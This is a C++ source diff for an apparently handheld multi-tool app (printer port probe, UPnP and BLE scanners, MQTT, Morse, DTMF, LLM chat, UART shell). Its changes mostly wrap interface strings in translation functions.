@@ -2445,16 +2438,16 @@ Screen make_wireguard(VM& vm, AssetManager& assets, const Stage& st) {
         return make_run(vm, assets, "WireGuard " + st.name, shell_worker("wg " + st.name, cmd));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Status (wg show)", "status"));
-    e.push_back(stage_entry(vm, id, "Up", "up"));
-    e.push_back(stage_entry(vm, id, "Down", "down"));
-    e.push_back(stage_entry(vm, id, "Config help", "help"));
+    e.push_back(stage_entry(vm, id, tr("Status (wg show)"), "status"));
+    e.push_back(stage_entry(vm, id, trc("WireGuard", "Up"), "up"));
+    e.push_back(stage_entry(vm, id, trc("WireGuard", "Down"), "down"));
+    e.push_back(stage_entry(vm, id, tr("Config help"), "help"));
     return make_options(vm, assets, "WireGuard", std::move(e));
 }
 
 Screen make_printer_ports(VM& vm, AssetManager& assets, const std::string& ip) {
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "Printer ports", "Service",
+        vm, assets, tr("Printer ports"), N_("Service"),
         [ip](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
              const screen::WardriveScreen::StatusFn& status) {
             struct P {
@@ -2466,21 +2459,21 @@ Screen make_printer_ports(VM& vm, AssetManager& assets, const std::string& ip) {
             std::vector<screen::WardriveRow> rows;
             for (const auto& p : kPorts) {
                 if (cancel) break;
-                status(sfmt("probing %u", p.port));
+                status(sfmt(tr("probing %u"), p.port));
                 const auto r = platform::tcp_probe(ip, p.port, 1000, false);
                 screen::WardriveRow row;
                 row.key = std::to_string(p.port);
                 row.name = p.name;
                 row.channel = std::to_string(p.port);
                 row.mark = r.open ? "OPEN" : "closed";
-                row.details = {{"Port", std::to_string(p.port)}, {"Host", ip}, {"Service", p.name}};
+                row.details = {{N_("Port"), std::to_string(p.port)}, {N_("Host"), ip}, {N_("Service"), p.name}};
                 rows.push_back(std::move(row));
                 set_rows(rows);
             }
             status(cancel ? "cancelled" : "done");
         });
     scr->set_show_rssi(false);
-    scr->set_column_headers("Port", "", "State");
+    scr->set_column_headers(N_("Port"), "", N_("State"));
     return scr;
 }
 
@@ -2503,7 +2496,7 @@ Worker printer_send_worker(std::string ip, std::string path) {
             log("file missing or larger than 8 MB");
             return;
         }
-        status("connecting " + ip + ":9100");
+        status(sfmt(tr("connecting %s:%u"), ip.c_str(), 9100u));
         int fd = connect_tcp(ip, 9100, 4000, cancel, err);
         if (fd < 0) {
             log("connect failed: " + err);
@@ -2520,7 +2513,7 @@ Worker printer_send_worker(std::string ip, std::string path) {
                 break;
             }
             sent += static_cast<size_t>(n);
-            status(sfmt("sent %zu/%ju", sent, static_cast<uintmax_t>(size)));
+            status(sfmt(tr("sent %zu/%ju"), sent, static_cast<uintmax_t>(size)));
         }
         close_fd(fd);
         log(sfmt("sent %zu bytes to %s", sent, ip.c_str()));
@@ -2530,35 +2523,35 @@ Worker printer_send_worker(std::string ip, std::string path) {
 Screen make_printer(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::Printer;
     if (st.name.empty()) {
-        return ask_then(vm, assets, id, "Printer", "printer IP", read_config_value("printer_ip.txt", ""), "menu");
+        return ask_then(vm, assets, id, tr("Printer"), tr("printer IP"), read_config_value("printer_ip.txt", ""), "menu");
     }
     if (st.name == "menu") {
         const std::string ip = st.arg;
-        if (!valid_host(ip)) return make_info(vm, assets, "Printer", "Invalid IP");
+        if (!valid_host(ip)) return make_info(vm, assets, tr("Printer"), "Invalid IP");
         write_text_file(tools::config_file("printer_ip.txt"), ip + "\n");
         std::vector<MenuEntry> e;
-        e.push_back(stage_entry(vm, id, "Check ports", "ports", ip));
-        e.push_back(stage_entry(vm, id, "Send file", "askfile", ip));
-        return make_options(vm, assets, "Printer " + ip, std::move(e));
+        e.push_back(stage_entry(vm, id, tr("Check ports"), "ports", ip));
+        e.push_back(stage_entry(vm, id, tr("Send file"), "askfile", ip));
+        return make_options(vm, assets, sfmt(tr("Printer %s"), ip.c_str()), std::move(e));
     }
     if (st.name == "ports") return make_printer_ports(vm, assets, st.arg);
     if (st.name == "askfile") {
         const std::string ip = st.arg;
-        return make_prompt(vm, assets, "Send file", "path under home -> " + ip + ":9100", "", [&vm, id, ip](const std::string& v) {
+        return make_prompt(vm, assets, tr("Send file"), sfmt(tr("path under home -> %s"), (ip + ":9100").c_str()), "", [&vm, id, ip](const std::string& v) {
             nav(vm, id, "send", ip + "|" + trim(v));
         });
     }
     if (st.name == "send") {
         const auto bar = st.arg.find('|');
-        if (bar == std::string::npos) return make_info(vm, assets, "Printer", "Bad request");
-        return make_run(vm, assets, "Print", printer_send_worker(st.arg.substr(0, bar), st.arg.substr(bar + 1)));
+        if (bar == std::string::npos) return make_info(vm, assets, tr("Printer"), "Bad request");
+        return make_run(vm, assets, tr("Print"), printer_send_worker(st.arg.substr(0, bar), st.arg.substr(bar + 1)));
     }
-    return make_info(vm, assets, "Printer", "Unknown step");
+    return make_info(vm, assets, tr("Printer"), "Unknown step");
 }
 
 Screen make_upnp_list(VM& vm, AssetManager& assets) {
     auto scr = std::make_unique<screen::WardriveScreen>(
-        vm, assets, "UPnP list", "Location",
+        vm, assets, tr("UPnP list"), N_("Location"),
         [](Cancel& cancel, const screen::WardriveScreen::RowsFn& set_rows,
            const screen::WardriveScreen::StatusFn& status) {
             status("M-SEARCH ssdp:all ...");
@@ -2577,14 +2570,14 @@ Screen make_upnp_list(VM& vm, AssetManager& assets) {
                 row.key = loc;
                 row.name = shorten(loc, 40);
                 row.mark = "UPNP";
-                row.details = {{"Location", loc.empty() ? "-" : loc},
-                               {"From", h.from.empty() ? "-" : h.from},
-                               {"Server", h.server.empty() ? "-" : h.server},
+                row.details = {{N_("Location"), loc.empty() ? "-" : loc},
+                               {N_("From"), h.from.empty() ? "-" : h.from},
+                               {N_("Server"), h.server.empty() ? "-" : h.server},
                                {"ST", h.st.empty() ? "-" : h.st}};
                 rows.push_back(std::move(row));
             }
             set_rows(std::move(rows));
-            status(hits.empty() ? "no UPnP devices answered" : sfmt("%zu location(s)", seen.size()));
+            status(hits.empty() ? N_("no UPnP devices answered") : sfmt(trn("%zu location", "%zu locations", seen.size()), seen.size()));
         });
     scr->set_show_channel(false);
     scr->set_show_rssi(false);
@@ -2801,7 +2794,7 @@ screen::WardriveScreen::WorkerFn ble_wall_worker(BleMode mode) {
         int scans = 0;
         bool ever = false;
         auto shown = [](const std::string& s) { return s.empty() ? std::string("\xE2\x80\x94") : s; };
-        status("scanning...");
+        status(N_("scanning..."));
         while (!cancel) {
             std::vector<platform::BleDevice> devs;
             std::string err;
@@ -2842,32 +2835,32 @@ screen::WardriveScreen::WorkerFn ble_wall_worker(BleMode mode) {
                 row.mark = badge;
                 row.radio = "ble";
                 row.details = {
-                    {"Type", cls.label},
-                    {"Device", badge},
+                    {N_("Type"), cls.label},
+                    {N_("Device"), badge},
                     {"MAC", d.address},
-                    {"Vendor", shown(cls.vendor)},
-                    {"Confidence", row.confidence},
-                    {"Name", clean_name.empty() ? std::string("(no name)") : clean_name},
-                    {"Address", d.address},
+                    {N_("Vendor"), shown(cls.vendor)},
+                    {N_("Confidence"), row.confidence},
+                    {N_("Name"), clean_name.empty() ? std::string(N_("(no name)")) : clean_name},
+                    {N_("Address"), d.address},
                     {"RSSI", sfmt("%d dBm", d.rssi)},
-                    {"Est. distance", est_distance_str(d.rssi)},
-                    {"Services", shown(d.services)},
-                    {"Mfg", shown(d.mfg_hex)},
-                    {"Seen", std::to_string(s.hits)},
+                    {N_("Est. distance"), est_distance_str(d.rssi)},
+                    {N_("Services"), shown(d.services)},
+                    {N_("Mfg"), shown(d.mfg_hex)},
+                    {N_("Seen"), std::to_string(s.hits)},
                 };
                 // AirTag / Find My: surface battery, state and key right under Type.
                 if (mode == BleMode::Airtag) {
                     FindMyInfo info;
                     if (parse_find_my_device(d, info)) {
                         std::vector<std::pair<std::string, std::string>> extra = {
-                            {"State", info.separated ? "separated (lost mode)" : "with owner / near"},
-                            {"Battery", find_my_battery_label(info.battery)},
+                            {N_("State"), info.separated ? N_("separated (lost mode)") : N_("with owner / near")},
+                            {N_("Battery"), find_my_battery_label(info.battery)},
                         };
-                        if (!info.key_prefix.empty()) extra.push_back({"Key", info.key_prefix});
+                        if (!info.key_prefix.empty()) extra.push_back({N_("Key"), info.key_prefix});
                         row.details.insert(row.details.begin() + 1, extra.begin(), extra.end());
                     }
                 } else if (!mtag.empty()) {
-                    row.details.insert(row.details.begin() + 1, {"Match", mtag});
+                    row.details.insert(row.details.begin() + 1, {N_("Match"), mtag});
                 }
                 s.row = std::move(row);
             }
@@ -2884,7 +2877,7 @@ screen::WardriveScreen::WorkerFn ble_wall_worker(BleMode mode) {
                 if (rows.size() >= 150) break;
             }
             set_rows(std::move(rows));
-            status(sfmt("%zu devices  %d scans", seen.size(), scans));
+            status(sfmt(trn("%zu device", "%zu devices", seen.size()), seen.size()) + "  " + sfmt(trn("%d scan", "%d scans", scans), scans));
             if (!sleep_cancel(cancel, 200)) break;
         }
     };
@@ -2894,7 +2887,7 @@ Screen make_ble_wall(VM& vm, AssetManager& assets, ToolId id, const std::string&
                      const char* title, const char* slug) {
     if (!platform::net_helpers_ready()) return ask_net_caps(vm, assets, id, param);
     if (Screen need = require_ble_radio(vm, assets, id, param); need) return need;
-    auto s = std::make_unique<screen::WardriveScreen>(vm, assets, title, "Device", ble_wall_worker(mode));
+    auto s = std::make_unique<screen::WardriveScreen>(vm, assets, tr(title), N_("Device"), ble_wall_worker(mode));
     s->set_save_slug(slug);
     s->set_show_channel(false);  // BLE has no Wi-Fi channel
     return s;
@@ -2903,9 +2896,9 @@ Screen make_ble_wall(VM& vm, AssetManager& assets, ToolId id, const std::string&
 Screen make_ble_disconnect(VM& vm, AssetManager& assets) {
     std::string err;
     const bool ok = platform::ble_power_off(err);
-    screen::InfoScreen::Fields fields = {{"result", ok ? "Bluetooth powered off" : "Could not power off"}};
-    if (!err.empty()) fields.push_back({"note", err});
-    return make_info_card(vm, assets, "BLE Disconnect", std::move(fields), ok ? "OK" : "error",
+    screen::InfoScreen::Fields fields = {{N_("result"), ok ? tr("Bluetooth powered off") : "Could not power off"}};
+    if (!err.empty()) fields.push_back({N_("note"), err});
+    return make_info_card(vm, assets, tr("BLE Disconnect"), std::move(fields), ok ? "OK" : "error",
                           ok ? view::StatusPillKind::Ok : view::StatusPillKind::Error);
 }
 
@@ -2920,7 +2913,7 @@ constexpr char kDtmfLayout[4][4] = {{'1', '2', '3', 'A'}, {'4', '5', '6', 'B'}, 
 Worker dtmf_listen_worker() {
     return [](Cancel& cancel, const Log& log, const Status& status) {
         constexpr int kRate = 8000;
-        status("listening...");
+        status(N_("listening..."));
         char last = 0;
         std::string decoded;
         while (!cancel) {
@@ -2960,7 +2953,7 @@ Worker dtmf_listen_worker() {
             if (found && found != last) {
                 decoded.push_back(found);
                 log(sfmt("key %c   seq: %s", found, decoded.c_str()));
-                status("decoded " + std::string(1, found));
+                status(sfmt(tr("decoded %c"), found));
             }
             last = found;
         }
@@ -2969,12 +2962,12 @@ Worker dtmf_listen_worker() {
 
 Screen make_dtmf(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::Dtmf;
-    if (st.name == "listen") return make_run(vm, assets, "Tone Listen", dtmf_listen_worker());
+    if (st.name == "listen") return make_run(vm, assets, tr("Tone Listen"), dtmf_listen_worker());
     if (st.name == "dialer") return std::make_unique<screen::DtmfDialerScreen>(vm, assets);
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Tone Dialer", "dialer"));
-    e.push_back(stage_entry(vm, id, "Listen", "listen"));
-    return make_options(vm, assets, "Tone Dialer", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Tone Dialer"), "dialer"));
+    e.push_back(stage_entry(vm, id, tr("Listen"), "listen"));
+    return make_options(vm, assets, tr("Tone Dialer"), std::move(e));
 }
 
 Screen make_text2sam(VM& vm, AssetManager& assets) {
@@ -3054,7 +3047,7 @@ Worker morse_mic_worker() {
         constexpr int kRate = 8000;
         constexpr int kWin = 80; // 10 ms
         const int unit_ms = 1200 / morse_wpm();
-        status("listening 8s for ~700 Hz tone...");
+        status(N_("listening 8s for ~700 Hz tone..."));
         std::vector<int16_t> pcm;
         std::string err;
         if (!platform::capture_pcm(pcm, kRate, 8000, err, cancel_ptr(cancel))) {
@@ -3104,19 +3097,19 @@ Worker morse_mic_worker() {
 
 Screen make_morse(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::Morse;
-    if (st.name == "ask_text") return ask_then(vm, assets, id, "Morse Text", "text to send", "", "text");
-    if (st.name == "ask_key") return ask_then(vm, assets, id, "Morse Key", "dots and dashes, e.g. .- -...", "", "key");
-    if (st.name == "text") return make_run(vm, assets, "Morse Send", morse_play_worker(st.arg, false));
-    if (st.name == "key") return make_run(vm, assets, "Morse Key", morse_play_worker(st.arg, true));
-    if (st.name == "mic") return make_run(vm, assets, "Morse Mic", morse_mic_worker());
+    if (st.name == "ask_text") return ask_then(vm, assets, id, tr("Morse Text"), tr("text to send"), "", "text");
+    if (st.name == "ask_key") return ask_then(vm, assets, id, tr("Morse Key"), tr("dots and dashes, e.g. .- -..."), "", "key");
+    if (st.name == "text") return make_run(vm, assets, tr("Morse Send"), morse_play_worker(st.arg, false));
+    if (st.name == "key") return make_run(vm, assets, tr("Morse Key"), morse_play_worker(st.arg, true));
+    if (st.name == "mic") return make_run(vm, assets, tr("Morse Mic"), morse_mic_worker());
     if (st.name == "letters") {
         std::vector<std::string> lines;
         for (char c = 'A'; c <= 'Z'; ++c) lines.push_back(sfmt("%c  %s", c, morse_code(c)));
         for (char c = '0'; c <= '9'; ++c) lines.push_back(sfmt("%c  %s", c, morse_code(c)));
-        return make_results(vm, assets, "Morse Letters", std::move(lines));
+        return make_results(vm, assets, tr("Morse Letters"), std::move(lines));
     }
     if (st.name == "ask_speed") {
-        return make_prompt(vm, assets, "Morse Speed", "words per minute (5-40)", std::to_string(morse_wpm()),
+        return make_prompt(vm, assets, tr("Morse Speed"), tr("words per minute (5-40)"), std::to_string(morse_wpm()),
                            [&vm, id](const std::string& v) {
                                const int w = std::max(5, std::min(40, std::atoi(trim(v).c_str())));
                                write_text_file(tools::config_file("morse_wpm.txt"), std::to_string(w) + "\n");
@@ -3124,12 +3117,12 @@ Screen make_morse(VM& vm, AssetManager& assets, const Stage& st) {
                            });
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Text", "ask_text"));
-    e.push_back(stage_entry(vm, id, "Key (dots/dashes)", "ask_key"));
-    e.push_back(stage_entry(vm, id, "Letters", "letters"));
-    e.push_back(stage_entry(vm, id, sfmt("Speed (%d WPM)", morse_wpm()), "ask_speed"));
-    e.push_back(stage_entry(vm, id, "Mic (decode)", "mic"));
-    return make_options(vm, assets, "Morse", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Text"), "ask_text"));
+    e.push_back(stage_entry(vm, id, tr("Key (dots/dashes)"), "ask_key"));
+    e.push_back(stage_entry(vm, id, tr("Letters"), "letters"));
+    e.push_back(stage_entry(vm, id, sfmt(tr("Speed (%d WPM)"), morse_wpm()), "ask_speed"));
+    e.push_back(stage_entry(vm, id, tr("Mic (decode)"), "mic"));
+    return make_options(vm, assets, tr("Morse"), std::move(e));
 }
 
 Worker mic_spectrum_worker() {
@@ -3178,7 +3171,7 @@ std::string newest_recording() {
 Worker mic_record_worker() {
     return [](Cancel& cancel, const Log& log, const Status& status) {
         constexpr int kRate = 16000;
-        status("recording 5s...");
+        status(N_("recording 5s..."));
         std::vector<int16_t> pcm;
         std::string err;
         if (!platform::capture_pcm(pcm, kRate, 5000, err, cancel_ptr(cancel))) {
@@ -3202,7 +3195,7 @@ Worker mic_play_worker() {
             log("no recordings yet");
             return;
         }
-        status("playing");
+        status(N_("playing"));
         log(path);
         std::string err;
         if (!platform::play_wav(path, err)) log("play failed: " + err);
@@ -3211,14 +3204,14 @@ Worker mic_play_worker() {
 
 Screen make_microphone(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::Microphone;
-    if (st.name == "spectrum") return make_run(vm, assets, "Mic Spectrum", mic_spectrum_worker());
-    if (st.name == "record") return make_run(vm, assets, "Mic Record", mic_record_worker());
-    if (st.name == "play") return make_run(vm, assets, "Mic Play", mic_play_worker());
+    if (st.name == "spectrum") return make_run(vm, assets, tr("Mic Spectrum"), mic_spectrum_worker());
+    if (st.name == "record") return make_run(vm, assets, tr("Mic Record"), mic_record_worker());
+    if (st.name == "play") return make_run(vm, assets, tr("Mic Play"), mic_play_worker());
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Spectrum", "spectrum"));
-    e.push_back(stage_entry(vm, id, "Record (5s)", "record"));
-    e.push_back(stage_entry(vm, id, "Play last", "play"));
-    return make_options(vm, assets, "Microphone", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Spectrum"), "spectrum"));
+    e.push_back(stage_entry(vm, id, tr("Record (5s)"), "record"));
+    e.push_back(stage_entry(vm, id, tr("Play last"), "play"));
+    return make_options(vm, assets, tr("Microphone"), std::move(e));
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -3306,7 +3299,7 @@ Worker mqtt_connect_worker(std::string arg) {
             return;
         }
         mqtt_drop(mqtt_fd());
-        status(sfmt("connecting %s:%u", host.c_str(), port));
+        status(sfmt(tr("connecting %s:%u"), host.c_str(), port));
         std::string err;
         int fd = connect_tcp(host, port, 5000, cancel, err);
         if (fd < 0) {
@@ -3365,7 +3358,7 @@ Worker mqtt_sub_worker(std::string topic) {
             return;
         }
         log("subscribing " + topic);
-        status("sub " + topic);
+        status(sfmt(tr("topic: %s"), topic.c_str()));
         while (!cancel) {
             uint8_t hdr = 0;
             std::string pl;
@@ -3426,8 +3419,8 @@ Worker mqtt_pub_worker(std::string arg) {
 Screen make_mqtt(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::Mqtt;
     if (st.name == "help") {
-        return make_info(vm, assets, "MQTT help",
-                         "Minimal MQTT 3.1.1, QoS 0, no TLS/auth.\n\n"
+        return make_info(vm, assets, tr("MQTT help"),
+                         tr("Minimal MQTT 3.1.1, QoS 0, no TLS/auth.\n\n"
                          "# Connect\n"
                          "host[:port] (default 1883)\n\n"
                          "# Subscribe\n"
@@ -3436,30 +3429,30 @@ Screen make_mqtt(VM& vm, AssetManager& assets, const Stage& st) {
                          "`topic message`\n\n"
                          "# Notes\n"
                          "- Connection stays open between screens.\n"
-                         "- Disconnect closes it.");
+                         "- Disconnect closes it."));
     }
-    if (st.name == "ask_connect") return ask_then(vm, assets, id, "MQTT Connect", "broker host[:port]", mqtt_broker(), "connect");
-    if (st.name == "ask_sub") return ask_then(vm, assets, id, "MQTT Subscribe", "topic filter", "#", "sub");
-    if (st.name == "ask_pub") return ask_then(vm, assets, id, "MQTT Publish", "topic message", "", "pub");
-    if (st.name == "connect") return make_run(vm, assets, "MQTT Connect", mqtt_connect_worker(st.arg));
-    if (st.name == "sub") return make_run(vm, assets, "MQTT Sub", mqtt_sub_worker(st.arg.empty() ? "#" : st.arg));
-    if (st.name == "pub") return make_run(vm, assets, "MQTT Pub", mqtt_pub_worker(st.arg));
+    if (st.name == "ask_connect") return ask_then(vm, assets, id, tr("MQTT Connect"), tr("broker host[:port]"), mqtt_broker(), "connect");
+    if (st.name == "ask_sub") return ask_then(vm, assets, id, tr("MQTT Subscribe"), tr("topic filter"), "#", "sub");
+    if (st.name == "ask_pub") return ask_then(vm, assets, id, tr("MQTT Publish"), tr("topic message"), "", "pub");
+    if (st.name == "connect") return make_run(vm, assets, tr("MQTT Connect"), mqtt_connect_worker(st.arg));
+    if (st.name == "sub") return make_run(vm, assets, tr("MQTT Sub"), mqtt_sub_worker(st.arg.empty() ? "#" : st.arg));
+    if (st.name == "pub") return make_run(vm, assets, tr("MQTT Pub"), mqtt_pub_worker(st.arg));
     if (st.name == "disconnect") {
         const int fd = mqtt_fd();
         if (fd >= 0) {
             mqtt_send(fd, 0xE0, {});
             mqtt_drop(fd);
         }
-        return make_info(vm, assets, "MQTT", "Disconnected");
+        return make_info(vm, assets, "MQTT", tr("Disconnected"));
     }
     const std::string b = mqtt_broker();
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Help", "help"));
-    e.push_back(stage_entry(vm, id, "Connect", "ask_connect"));
-    e.push_back(stage_entry(vm, id, "Subscribe", "ask_sub"));
-    e.push_back(stage_entry(vm, id, "Publish", "ask_pub"));
-    e.push_back(stage_entry(vm, id, "Disconnect", "disconnect"));
-    const std::string title = b.empty() ? "MQTT · off" : ("MQTT · " + b);
+    e.push_back(stage_entry(vm, id, tr("Help"), "help"));
+    e.push_back(stage_entry(vm, id, tr("Connect"), "ask_connect"));
+    e.push_back(stage_entry(vm, id, tr("Subscribe"), "ask_sub"));
+    e.push_back(stage_entry(vm, id, tr("Publish"), "ask_pub"));
+    e.push_back(stage_entry(vm, id, tr("Disconnect"), "disconnect"));
+    const std::string title = "MQTT · " + (b.empty() ? tr("off") : b);
     return make_options(vm, assets, title, std::move(e));
 }
 
@@ -3551,7 +3544,7 @@ Worker llm_chat_worker(std::string prompt) {
 Screen make_llm(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::LlmChat;
     if (st.name == "set_url") {
-        return make_prompt(vm, assets, "LLM URL", "e.g. http://host:11434/api/generate",
+        return make_prompt(vm, assets, tr("LLM URL"), "e.g. http://host:11434/api/generate",
                            read_config_value("llm_url.txt", "http://127.0.0.1:11434/api/generate"),
                            [&vm, id](const std::string& v) {
                                const std::string u = trim(v);
@@ -3560,26 +3553,26 @@ Screen make_llm(VM& vm, AssetManager& assets, const Stage& st) {
                            });
     }
     if (st.name == "set_model") {
-        return make_prompt(vm, assets, "LLM model", "model name", read_config_value("llm_model.txt", "llama3.2"),
+        return make_prompt(vm, assets, tr("LLM model"), tr("model name"), read_config_value("llm_model.txt", "llama3.2"),
                            [&vm, id](const std::string& v) {
                                const std::string m = trim(v);
                                if (!m.empty()) write_text_file(tools::config_file("llm_model.txt"), m + "\n");
                                nav(vm, id, "");
                            });
     }
-    if (st.name == "ask_chat") return ask_then(vm, assets, id, "LLM Chat", "message", "", "chat");
-    if (st.name == "chat") return make_run(vm, assets, "LLM Chat", llm_chat_worker(st.arg));
+    if (st.name == "ask_chat") return ask_then(vm, assets, id, tr("LLM Chat"), tr("message"), "", "chat");
+    if (st.name == "chat") return make_run(vm, assets, tr("LLM Chat"), llm_chat_worker(st.arg));
     if (st.name == "uart") {
-        return make_info(vm, assets, "UART LLM",
-                         "Accessory: UART-attached LLM module.\n\n"
-                         "Wire it to the Grove UART, then use Modules > UART Shell to talk to it.");
+        return make_info(vm, assets, tr("UART LLM"),
+                         tr("Accessory: UART-attached LLM module.\n\n"
+                            "Wire it to the Grove UART, then use Modules > UART Shell to talk to it."));
     }
     std::vector<MenuEntry> e;
-    e.push_back(stage_entry(vm, id, "Chat", "ask_chat"));
-    e.push_back(stage_entry(vm, id, "Settings: URL", "set_url"));
-    e.push_back(stage_entry(vm, id, "Settings: Model", "set_model"));
-    e.push_back(stage_entry(vm, id, "UART LLM (accessory)", "uart"));
-    return make_options(vm, assets, "LLM Chat", std::move(e));
+    e.push_back(stage_entry(vm, id, tr("Chat"), "ask_chat"));
+    e.push_back(stage_entry(vm, id, tr("Settings: URL"), "set_url"));
+    e.push_back(stage_entry(vm, id, tr("Settings: Model"), "set_model"));
+    e.push_back(stage_entry(vm, id, tr("UART LLM (accessory)"), "uart"));
+    return make_options(vm, assets, tr("LLM Chat"), std::move(e));
 }
 
 // ---------------------------------------------------------------------------------------------
@@ -3660,8 +3653,8 @@ bool copy_pcconnect_tree(const fs::path& src, const fs::path& dst, std::string& 
 }
 
 Screen make_pcconnect_howto(VM& vm, AssetManager& assets) {
-    return make_info(vm, assets, "How to use",
-                     "PC Connect lets THIS Cardputer Zero (the host) drive the radios of a Cardputer "
+    return make_info(vm, assets, tr("How to use"),
+                     tr("PC Connect lets THIS Cardputer Zero (the host) drive the radios of a Cardputer "
                      "ADV plugged in over USB. The ADV is used as the antenna / radio peripheral.\n"
                      "\n"
                      "# Roles\n"
@@ -3683,12 +3676,12 @@ Screen make_pcconnect_howto(VM& vm, AssetManager& assets) {
                      "# Notes\n"
                      "- Optional: `--port /dev/ttyACM0`\n"
                      "- The script runs on the HOST (this Zero, or a PC) - not inside the ADV firmware. "
-                     "The Zero ships and exports the scripts.");
+                     "The Zero ships and exports the scripts."));
 }
 
 Screen make_pcconnect_needs(VM& vm, AssetManager& assets) {
-    return make_info(vm, assets, "What you need",
-                     std::string("# Hardware\n") +
+    return make_info(vm, assets, tr("What you need"),
+                     sfmt(tr("# Hardware\n"
                          "- Antenna: Cardputer ADV with kvxputer (full build), PC Connect app\n"
                          "- Host: this Cardputer Zero (or a Linux/macOS PC)\n"
                          "- Data-capable USB cable (ADV -> host)\n"
@@ -3705,15 +3698,15 @@ Screen make_pcconnect_needs(VM& vm, AssetManager& assets) {
                          "# Optional modules\n"
                          "- IR RX, CC1101 / RF433R, RFID2/RC522, PN532 — same Config as on-device apps.\n"
                          "\n"
-                         "# Export path\n" +
-                         pcconnect_export_dir());
+                         "# Export path\n%s"),
+                         pcconnect_export_dir().c_str()));
 }
 
 Screen make_pcconnect_scripts(VM& vm, AssetManager& assets, const Stage& st) {
     const ToolId id = ToolId::PcConnectScripts;
     const fs::path root = pcconnect_bundle_root(assets);
     if (root.empty()) {
-        return make_info(vm, assets, "PC Connect", "Bundled scripts missing from assets.");
+        return make_info(vm, assets, "PC Connect", "Bundled scripts missing from assets."); // i18n-ignore: error
     }
 
     if (st.name == "view") {
@@ -3736,22 +3729,22 @@ Screen make_pcconnect_scripts(VM& vm, AssetManager& assets, const Stage& st) {
     }
 
     std::vector<MenuEntry> e;
-    e.push_back({"How to use", [&vm]() { vm.open_tool(ToolId::PcConnectHowTo); }});
-    e.push_back({"What you need", [&vm]() { vm.open_tool(ToolId::PcConnectNeeds); }});
-    e.push_back({"Export all to config", [&vm]() { vm.open_tool(ToolId::PcConnectExport); }});
+    e.push_back({tr("How to use"), [&vm]() { vm.open_tool(ToolId::PcConnectHowTo); }});
+    e.push_back({tr("What you need"), [&vm]() { vm.open_tool(ToolId::PcConnectNeeds); }});
+    e.push_back({tr("Export all to config"), [&vm]() { vm.open_tool(ToolId::PcConnectExport); }});
     for (const auto& rel : list_pcconnect_scripts(root)) {
         e.push_back(stage_entry(vm, id, rel, "view", rel));
     }
-    if (e.size() <= 3) e.push_back({"(no scripts found)", [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "PC Connect scripts", std::move(e));
+    if (e.size() <= 3) e.push_back({tr("(no scripts found)"), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("PC Connect scripts"), std::move(e));
 }
 
 Screen make_pcconnect_export(VM& vm, AssetManager& assets) {
     const fs::path root = pcconnect_bundle_root(assets);
     const std::string dest = pcconnect_export_dir();
-    return make_run(vm, assets, "Export PC Connect", [root, dest](Cancel& cancel, const Log& log, const Status& status) {
+    return make_run(vm, assets, tr("Export PC Connect"), [root, dest](Cancel& cancel, const Log& log, const Status& status) {
         (void)cancel;
-        status("Copying scripts…");
+        status(N_("Copying scripts…"));
         if (root.empty()) {
             log("bundled PC Connect scripts not found");
             return;
@@ -3858,8 +3851,8 @@ Screen make_scripts(VM& vm, AssetManager& assets, const Stage& st) {
     std::sort(names.begin(), names.end());
     std::vector<MenuEntry> e;
     for (const auto& n : names) e.push_back(stage_entry(vm, id, n, "run", n));
-    if (e.empty()) e.push_back({"No scripts in " + dir, [&vm]() { vm.go_back(); }});
-    return make_options(vm, assets, "Local scripts", std::move(e));
+    if (e.empty()) e.push_back({sfmt(tr("No scripts in %s"), dir.c_str()), [&vm]() { vm.go_back(); }});
+    return make_options(vm, assets, tr("Local scripts"), std::move(e));
 }
 
 Worker uart_worker(std::string arg) {
@@ -3899,12 +3892,12 @@ Worker uart_worker(std::string arg) {
 }
 
 Screen make_uart_shell(VM& vm, AssetManager& assets, const Stage& st) {
-    if (st.name == "run") return make_run(vm, assets, "UART Shell", uart_worker(st.arg));
-    return ask_then(vm, assets, ToolId::UartShell, "UART Shell", "baud [text to send], default 115200", "115200", "run");
+    if (st.name == "run") return make_run(vm, assets, tr("UART Shell"), uart_worker(st.arg));
+    return ask_then(vm, assets, ToolId::UartShell, tr("UART Shell"), tr("baud [text to send], default 115200"), "115200", "run");
 }
 
 Screen make_bus_scan(VM& vm, AssetManager& assets) {
-    return make_info_card(vm, assets, "Bus Scanner", [](Cancel&, screen::InfoScreen::Fields& fields,
+    return make_info_card(vm, assets, tr("Bus Scanner"), [](Cancel&, screen::InfoScreen::Fields& fields,
                                                         std::string& status, view::StatusPillKind& kind) {
         std::string err;
         const auto hits = platform::scan_all_i2c(err);
@@ -3917,13 +3910,13 @@ Screen make_bus_scan(VM& vm, AssetManager& assets) {
             }
             fields.push_back({"addr", sfmt("0x%02X", h.address)});
         }
-        if (hits.empty() && err.empty()) fields.push_back({"I2C", "no devices found"});
+        if (hits.empty() && err.empty()) fields.push_back({"I2C", tr("no devices found")});
         fields.push_back({"SPI0", "MOSI GPIO10 (19)"});
         fields.push_back({"SPI0", "MISO GPIO9 (21)"});
         fields.push_back({"SPI0", "SCLK GPIO11 (23)"});
         fields.push_back({"SPI0", "CE0 GPIO8 (24)"});
         fields.push_back({"SPI0", "CE1 GPIO7 (26)"});
-        fields.push_back({"note", "Verify against your cap/board."});
+        fields.push_back({"note", tr("Verify against your cap/board.")});
         status = hits.empty() ? "empty" : (std::to_string(hits.size()) + " hits");
